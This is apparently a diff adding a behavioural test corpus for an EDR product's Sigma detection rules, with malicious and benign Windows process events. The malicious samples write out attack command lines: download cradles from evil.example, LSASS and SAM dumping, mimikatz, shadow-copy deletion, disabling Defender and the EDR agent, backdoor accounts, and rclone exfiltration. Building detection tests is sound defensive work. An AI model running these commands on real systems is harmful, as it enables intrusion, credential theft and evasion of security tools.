@@ -1,0 +1,415 @@
+# Behavioral test corpus for the shipped Sigma rules.
+# Every sample lists the exact set of rule ids it must trigger; benign samples
+# must trigger nothing. Run: sigma_tests <rules/sigma> <tests/sigma_samples.yml>
+
+# ----------------------------------------------------------------- malicious
+- name: EDR test trigger
+  event:
+    Image: C:\Windows\System32\cmd.exe
+    CommandLine: cmd /c echo BASTION-EDR-TEST-7c1f & pause
+  expect: [24016934-b134-4c4e-bfab-25fe351627f4]
+
+- name: encoded powershell (no hidden window)
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    OriginalFileName: PowerShell.EXE
+    CommandLine: powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA
+  expect: [9fdc8524-7bb8-4171-993c-f9060ab1e56e]
+
+- name: encoded hidden powershell dropper
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgA
+  expect: [9fdc8524-7bb8-4171-993c-f9060ab1e56e, e4f25ad5-7914-4ab3-a539-f36411957362]
+
+- name: powershell download cradle
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell -c "IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a.ps1')"
+  expect: [41cc2654-2144-4b9d-a91f-0675d7a010b5]
+
+- name: certutil download
+  event:
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil.exe -urlcache -split -f http://evil.example/p.exe C:\Users\Public\p.exe
+  expect: [98e79325-506d-4a58-8997-058b9347b933]
+
+- name: certutil decode
+  event:
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil /decode payload.b64 payload.exe
+  expect: [e57f9996-3551-4c96-92c1-53d0228b449f]
+
+- name: bitsadmin transfer
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    CommandLine: bitsadmin /transfer job /download /priority high https://evil.example/x.exe C:\temp\x.exe
+  expect: [205d40ff-007b-4d68-a19c-496dc7f69e6d]
+
+- name: mshta remote hta
+  event:
+    Image: C:\Windows\SysWOW64\mshta.exe
+    CommandLine: mshta.exe https://evil.example/a.hta
+  expect: [1cffb94d-0441-4e2c-9903-1f4729b4e850]
+
+- name: regsvr32 squiblydoo
+  event:
+    Image: C:\Windows\System32\regsvr32.exe
+    CommandLine: regsvr32 /s /n /u /i:http://evil.example/file.sct scrobj.dll
+  expect: [2ca7696b-d787-4acc-a949-be2582a9c6f1]
+
+- name: rundll32 javascript
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    CommandLine: rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();
+  expect: [fa8bfa09-6cbc-4a87-a75b-338487217008]
+
+- name: vssadmin delete shadows
+  event:
+    Image: C:\Windows\System32\vssadmin.exe
+    CommandLine: vssadmin.exe Delete Shadows /All /Quiet
+  expect: [35e11acc-6255-49e8-8e8d-c5cd3f30659b]
+
+- name: wmic shadowcopy delete
+  event:
+    Image: C:\Windows\System32\wbem\WMIC.exe
+    CommandLine: wmic shadowcopy delete
+  expect: [35e11acc-6255-49e8-8e8d-c5cd3f30659b]
+
+- name: bcdedit recovery off
+  event:
+    Image: C:\Windows\System32\bcdedit.exe
+    CommandLine: bcdedit /set {default} recoveryenabled No
+  expect: [4375b218-8ac4-4df3-a4de-375c57d2b80d]
+
+- name: word spawning powershell
+  event:
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe -c whoami
+  expect: [6dabdfee-1503-4fa0-a2f4-c39b01304219]
+
+- name: comsvcs minidump
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    CommandLine: rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump 624 C:\temp\lsass.dmp full
+  expect: [2df24417-9497-4fbb-b00d-a38b8c710091]
+
+- name: procdump lsass
+  event:
+    Image: C:\tools\procdump64.exe
+    CommandLine: procdump64.exe -accepteula -ma lsass.exe lsass.dmp
+  expect: [82ad34bd-55fa-405a-83a2-f7d92b85ffe5]
+
+- name: mimikatz
+  event:
+    Image: C:\Users\bob\Downloads\m.exe
+    CommandLine: m.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+  expect: [ed91f37d-5e1d-4522-a58c-ea112a705d5e]
+
+- name: schtasks persistence from appdata
+  event:
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /sc minute /mo 5 /tn Updater /tr C:\Users\bob\AppData\Roaming\upd.exe
+  expect: [50dfc0f3-904d-4d65-be08-aeb1379a8282]
+
+- name: run key persistence
+  event:
+    Image: C:\Windows\System32\reg.exe
+    CommandLine: reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v upd /d C:\Users\Public\u.exe /f
+  expect: [12068531-0ec5-4b06-94bd-4ebe2dfcb3bb]
+
+- name: defender realtime off
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell Set-MpPreference -DisableRealtimeMonitoring $true
+  expect: [156e2af7-8de0-4636-aa4b-e6074514c9f1]
+
+- name: defender service stop via sc
+  event:
+    Image: C:\Windows\System32\sc.exe
+    CommandLine: sc stop WinDefend
+  expect: [156e2af7-8de0-4636-aa4b-e6074514c9f1]
+
+- name: taskkill bastion
+  event:
+    Image: C:\Windows\System32\taskkill.exe
+    CommandLine: taskkill /f /im BastionAgent.exe
+  expect: [eb6c50f6-eaaa-4652-ab52-130f15f67787]
+
+- name: sc delete bastion
+  event:
+    Image: C:\Windows\System32\sc.exe
+    CommandLine: sc delete BastionDrv
+  expect: [eb6c50f6-eaaa-4652-ab52-130f15f67787]
+
+- name: fltmc unload
+  event:
+    Image: C:\Windows\System32\fltMC.exe
+    CommandLine: fltmc unload BastionDrv
+  expect: [eb6c50f6-eaaa-4652-ab52-130f15f67787]
+
+- name: clear security log
+  event:
+    Image: C:\Windows\System32\wevtutil.exe
+    CommandLine: wevtutil cl Security
+  expect: [67521351-52fc-4ee4-b73a-451c4063676b]
+
+- name: net user add
+  event:
+    Image: C:\Windows\System32\net.exe
+    CommandLine: net user backdoor P@ssw0rd! /add
+  expect: [5e8622ff-c34e-466a-af77-681a73a1a084]
+
+- name: localgroup admin add
+  event:
+    Image: C:\Windows\System32\net1.exe
+    CommandLine: net1 localgroup administrators backdoor /add
+  expect: [6c321dd4-f346-4162-83a2-fd73fe673da5]
+
+- name: wmic process call create
+  event:
+    Image: C:\Windows\System32\wbem\WMIC.exe
+    CommandLine: wmic /node:10.0.0.7 process call create "cmd.exe /c whoami"
+  expect: [53bee2a8-0057-4bba-b879-9b47a8c43dfb]
+
+- name: exe from users public
+  event:
+    Image: C:\Users\Public\svchost.exe
+    CommandLine: C:\Users\Public\svchost.exe
+  expect: [2678c992-e60f-4a00-840d-c9115a72762d]
+
+- name: whoami all
+  event:
+    Image: C:\Windows\System32\whoami.exe
+    CommandLine: whoami /all
+  expect: [deeb32a5-5d6d-4092-b7d1-a26d7390cfc7]
+
+- name: domain admins enumeration
+  event:
+    Image: C:\Windows\System32\net.exe
+    CommandLine: net group "domain admins" /domain
+  expect: [e15231b0-9836-4d49-bb17-3c8dbf26bb83]
+
+- name: nltest trusts
+  event:
+    Image: C:\Windows\System32\nltest.exe
+    CommandLine: nltest /domain_trusts /all_trusts
+  expect: [e15231b0-9836-4d49-bb17-3c8dbf26bb83]
+
+- name: reg save sam
+  event:
+    Image: C:\Windows\System32\reg.exe
+    CommandLine: reg save HKLM\SAM C:\temp\sam.save
+  expect: [30564292-b97e-4152-9383-080c55c9933e]
+
+- name: ntdsutil ifm
+  event:
+    Image: C:\Windows\System32\ntdsutil.exe
+    CommandLine: ntdsutil "ac i ntds" "ifm" "create full c:\temp" q q
+  expect: [94d421ab-916e-4600-9bba-1f604a5ba2ec]
+
+- name: firewall off
+  event:
+    Image: C:\Windows\System32\netsh.exe
+    CommandLine: netsh advfirewall set allprofiles state off
+  expect: [5f44d35e-2f2a-4aa8-85c3-9fca3b2f8ba0]
+
+- name: portproxy
+  event:
+    Image: C:\Windows\System32\netsh.exe
+    CommandLine: netsh interface portproxy add v4tov4 listenport=8443 connectaddress=10.0.0.9 connectport=3389
+  expect: [4e2f2c6a-1f92-44e0-ba78-345f49565648]
+
+- name: wscript from downloads
+  event:
+    Image: C:\Windows\System32\wscript.exe
+    CommandLine: '"C:\Windows\System32\WScript.exe" "C:\Users\bob\Downloads\invoice_8812.js"'
+  expect: [53defb2e-e5fa-4b4f-ac1e-2fd168c0ca53]
+
+- name: fodhelper uac bypass
+  event:
+    ParentImage: C:\Windows\System32\fodhelper.exe
+    Image: C:\Windows\System32\cmd.exe
+    CommandLine: cmd.exe
+  expect: [0cad635d-ac32-4e3b-a0c9-4d79a728e719]
+
+- name: rclone to mega
+  event:
+    Image: C:\ProgramData\r.exe
+    Description: Rsync for cloud storage
+    CommandLine: r.exe copy C:\shares\finance mega:loot --transfers 8
+  expect: [dae5bdcb-4a1c-4ed6-a1cb-7c05fbbf3494]
+
+- name: amsi bypass
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell -c "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')"
+  expect: [800e678a-cf2e-4e38-b65c-21d43892db2e]
+
+- name: iis webshell
+  event:
+    ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+    Image: C:\Windows\System32\cmd.exe
+    CommandLine: cmd.exe /c whoami
+  expect: [b079f5ae-92cf-434a-a8d8-0700f2dcdc9b]
+
+- name: installutil uninstall proxy
+  event:
+    Image: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe
+    CommandLine: InstallUtil.exe /logfile= /LogToConsole=false /U C:\Users\Public\a.dll
+  expect: [cbecfc90-778c-420e-a280-55a1389e3e6a]
+
+- name: cmdkey list
+  event:
+    Image: C:\Windows\System32\cmdkey.exe
+    CommandLine: cmdkey /list
+  expect: [308275f3-6b8f-40fd-9c26-8e373fb67d69]
+
+- name: vssadmin create shadow
+  event:
+    Image: C:\Windows\System32\vssadmin.exe
+    CommandLine: 'vssadmin create shadow /for=C:'
+  expect: [59ca56be-5db0-42b8-846f-afd3bbfc16de]
+
+# -------------------------------------------------------------------- benign
+- name: explorer
+  event:
+    Image: C:\Windows\explorer.exe
+    CommandLine: C:\Windows\Explorer.EXE
+    ParentImage: C:\Windows\System32\userinit.exe
+  expect: []
+
+- name: chrome renderer
+  event:
+    Image: C:\Program Files\Google\Chrome\Application\chrome.exe
+    CommandLine: '"C:\Program Files\Google\Chrome\Application\chrome.exe" --type=renderer --enable-features=x --lang=en-US'
+  expect: []
+
+- name: svchost
+  event:
+    Image: C:\Windows\System32\svchost.exe
+    CommandLine: C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule
+  expect: []
+
+- name: powershell running a script file
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Scripts\inventory.ps1
+  expect: []
+
+- name: powershell get-process
+  event:
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell -Command Get-Process | Sort-Object CPU -Descending
+  expect: []
+
+- name: certutil hashfile
+  event:
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil -hashfile setup.exe SHA256
+  expect: []
+
+- name: schtasks query
+  event:
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /query /fo LIST /v
+  expect: []
+
+- name: reg query run key
+  event:
+    Image: C:\Windows\System32\reg.exe
+    CommandLine: reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+  expect: []
+
+- name: reg save software hive
+  event:
+    Image: C:\Windows\System32\reg.exe
+    CommandLine: reg save HKLM\SOFTWARE C:\backup\software.hiv
+  expect: []
+
+- name: net use
+  event:
+    Image: C:\Windows\System32\net.exe
+    CommandLine: 'net use Z: \\fileserver\share /persistent:yes'
+  expect: []
+
+- name: plain whoami
+  event:
+    Image: C:\Windows\System32\whoami.exe
+    CommandLine: whoami
+  expect: []
+
+- name: rundll32 control panel
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    CommandLine: rundll32.exe shell32.dll,Control_RunDLL desk.cpl
+  expect: []
+
+- name: wmic os query
+  event:
+    Image: C:\Windows\System32\wbem\WMIC.exe
+    CommandLine: wmic os get caption,version
+  expect: []
+
+- name: netsh wlan
+  event:
+    Image: C:\Windows\System32\netsh.exe
+    CommandLine: netsh wlan show profiles
+  expect: []
+
+- name: sc query defender
+  event:
+    Image: C:\Windows\System32\sc.exe
+    CommandLine: sc query WinDefend
+  expect: []
+
+- name: msiexec install
+  event:
+    Image: C:\Windows\System32\msiexec.exe
+    CommandLine: msiexec.exe /i C:\Users\bob\Downloads\BastionEndpoint.msi /qn
+  expect: []
+
+- name: git
+  event:
+    Image: C:\Program Files\Git\cmd\git.exe
+    CommandLine: git pull --rebase origin main
+    ParentImage: C:\Program Files\Microsoft VS Code\Code.exe
+  expect: []
+
+- name: excel opening a file
+  event:
+    Image: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+    CommandLine: '"C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE" "C:\Users\bob\Documents\budget.xlsx"'
+    ParentImage: C:\Windows\explorer.exe
+  expect: []
+
+- name: vssadmin list shadows
+  event:
+    Image: C:\Windows\System32\vssadmin.exe
+    CommandLine: vssadmin list shadows
+  expect: []
+
+- name: wevtutil query
+  event:
+    Image: C:\Windows\System32\wevtutil.exe
+    CommandLine: wevtutil qe Security /c:5 /f:text
+  expect: []
+
+- name: cscript slmgr
+  event:
+    Image: C:\Windows\System32\cscript.exe
+    CommandLine: cscript.exe C:\Windows\System32\slmgr.vbs /dli
+  expect: []
+
+- name: bcdedit enum
+  event:
+    Image: C:\Windows\System32\bcdedit.exe
+    CommandLine: bcdedit /enum
+  expect: []
+
+- name: net localgroup list
+  event:
+    Image: C:\Windows\System32\net.exe
+    CommandLine: net localgroup administrators
+  expect: []
